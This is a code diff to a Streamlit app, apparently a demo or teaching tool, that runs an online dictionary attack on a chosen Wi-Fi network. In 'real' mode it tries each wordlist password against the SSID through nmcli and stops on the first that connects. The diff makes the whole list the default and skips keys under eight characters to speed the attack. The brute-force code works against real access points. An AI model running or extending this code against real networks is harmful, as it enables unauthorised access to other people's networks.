@@ -261,39 +261,48 @@ with tab0:
              "the animation (use it with no AP around, or to rehearse).")
     real = mode.startswith("🔴")
 
-    st.info("💡 **For a hands-off run of the WHOLE list** (doesn't freeze the browser), run "
-            "the standalone auto-cracker in a terminal — it tries every password in order and "
-            "stops the moment one connects:\n\n"
-            f"```bash\ncd live\nuv run python wifi_crack.py --scan            # list networks\n"
-            f"uv run python wifi_crack.py \"{ssid or '<SSID>'}\"      # attack it automatically\n```")
-
-    cset = st.columns(2)
+    cset = st.columns([2, 2])
     n_try = cset[0].number_input("How many to try (from line 1)", min_value=1,
-                                 max_value=len(words), value=min(50, len(words)), step=10,
+                                 max_value=len(words), value=len(words), step=10,
                                  key="wifi_ntry",
-                                 help="Real online attempts take a few seconds each, so start "
-                                      "small. Reorder the file to put likely guesses at the top.")
+                                 help="Defaults to the WHOLE list. Each real attempt takes a "
+                                      "few seconds, so put likely guesses near the top. It "
+                                      "runs right here and stops the moment one connects.")
+    skip_short = cset[1].checkbox("Skip passwords under 8 chars (invalid Wi-Fi keys)",
+                                  value=real, key="wifi_skipshort",
+                                  help="WPA2 keys must be ≥8 characters, so shorter famous "
+                                       "passwords can never work — skipping them saves time.")
     known = ""
     if not real:
-        known = cset[1].text_input("(Simulated) which password is the right one?",
-                                   value="", key="wifi_known",
-                                   help="For the animation to 'find' one, type the AP's real "
-                                        "password; leave blank to just run through the list.")
+        known = st.text_input("(Simulated) which password is the right one?", value="",
+                              key="wifi_known",
+                              help="For the animation to 'find' one, type the AP's real "
+                                   "password; leave blank to just run through the list.")
 
-    if st.button("🚀 Start the attack", type="primary", disabled=not ssid, key="wifi_bf"):
+    if st.button("🚀 Start the attack — try every password automatically",
+                 type="primary", disabled=not ssid, key="wifi_bf"):
         subset = words[:int(n_try)]
-        ph = st.empty(); start = time.time(); recent = []; found = None
+        ph = st.empty(); start = time.time(); recent = []; found = None; tried = 0
         for i, pw in enumerate(subset, 1):
+            if skip_short and len(pw) < 8:
+                recent.append(f"  –  line {i:>3}: {pw}  (skipped, <8 chars)"); recent = recent[-12:]
+                with ph.container():
+                    term_block(f"dictionary attack on {ssid}",
+                               f"      skipping short key on line {i}…\n\n"
+                               + "\n".join(recent), running=True)
+                continue
+            tried += 1
             if real:
                 ok, msg = wifi_crack.try_password(ssid, pw)   # cleans stale profile each try
             else:
                 ok, msg = (known.strip() != "" and pw == known.strip()), "simulated"
                 time.sleep(0.15)
             elapsed = time.time() - start
-            recent.append(f"  {'✓' if ok else '✗'}  line {i:>3}: {pw}"); recent = recent[-10:]
+            recent.append(f"  {'✓' if ok else '✗'}  line {i:>3}: {pw}"); recent = recent[-12:]
             lines = [f"      target SSID : {ssid}",
                      f"      mode        : {'REAL (nmcli connect)' if real else 'SIMULATED'}",
-                     f"      [{fmt(elapsed)}] attempt {i}/{len(subset)}", "",
+                     f"      [{fmt(elapsed)}] attempt {i}/{len(subset)} "
+                     f"({tried} actually dialed)", "",
                      f"      trying  ->  {pw}", "", "      recent:", *recent]
             if ok:
                 lines += ["", f"      ✅ CONNECTED with: {pw}"]
